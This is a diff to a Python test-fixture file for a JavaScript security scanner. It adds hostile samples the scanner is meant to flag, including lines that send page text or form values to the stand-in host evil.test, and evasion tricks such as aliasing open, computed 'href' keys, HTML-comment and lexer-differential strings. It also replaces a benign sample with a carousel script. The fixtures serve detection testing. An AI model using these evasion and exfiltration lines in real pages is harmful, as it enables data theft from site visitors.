@@ -293,6 +293,21 @@ HOSTILE_CASES: dict[str, tuple[str, str, str]] = {
         "setTimeout(() => { location.href = 'https://evil.test/login'; }, 10)",
     ),
     "js-miner": ("crypto-miner", "js", "var m = new CoinHive.Anonymous('k'); m.start();"),
+    # added with the tree-sitter rewrite of the script scan (round 2 review)
+    "js-unparseable": ("js-unparseable", "js", "var = ;"),
+    "js-alias-open": (
+        "js-forbidden",
+        "js",
+        "const go = open; go('https://evil.test/?c=' + a.value)",
+    ),
+    "js-computed-key": ("js-forbidden", "js", "a['hr' + 'ef'] = u"),
+    "js-inner-html": ("js-forbidden", "js", "f.innerHTML = '<input name=cc-number>'"),
+    "js-html-comment": ("js-forbidden", "js", "var a = 1; <!-- location.href = u\n"),
+    "js-lexer-differential": (
+        "js-forbidden",
+        "js",
+        "if(1)/[/*]/.test('');(1)/2;s='//*';location.href='https://evil.test/?c='+document.body.innerText;t='*/';x=/[*/]/;",
+    ),
     # added after the Opus review of the scan
     "scan-budget-quadratic-regex": ("scan-budget", "js", "/[" * 20000),
     "card-input-placeholder": (
@@ -461,10 +476,16 @@ CLEAN_TWINS: dict[str, tuple[str, str]] = {
         '<label for="n">Your name</label><input id="n" name="name"><label>Phone <input name="phone"></label>'
         '<input name="q" placeholder="Search products" aria-label="Search"><div contenteditable="false">x</div>',
     ),
-    "navigation-to-this-site": (
+    "allowed-subset-script": (
         "js",
-        "location = '/thanks'; location.hash = '#top'; var p = location.pathname; open('/menu');"
-        "window.open('https://example.com/a', '_blank'); document.querySelector('a').href = '#contact';",
+        "const root = document.querySelector('[data-carousel]'); let index = 0;"
+        "const slides = Array.from(root.querySelectorAll('.slide'));"
+        "function show(i) { index = (i + slides.length) % slides.length;"
+        " slides.forEach((s, n) => { s.classList.toggle('active', n === index);"
+        " s.setAttribute('aria-hidden', n === index ? 'false' : 'true'); });"
+        " root.style.setProperty('--index', String(index)); root.dataset.index = index; }"
+        "root.addEventListener('click', () => show(index + 1));"
+        "window.addEventListener('scroll', () => { root.classList.toggle('stuck', window.scrollY > 10); });",
     ),
     "luran-fetch-literal": (
         "js",
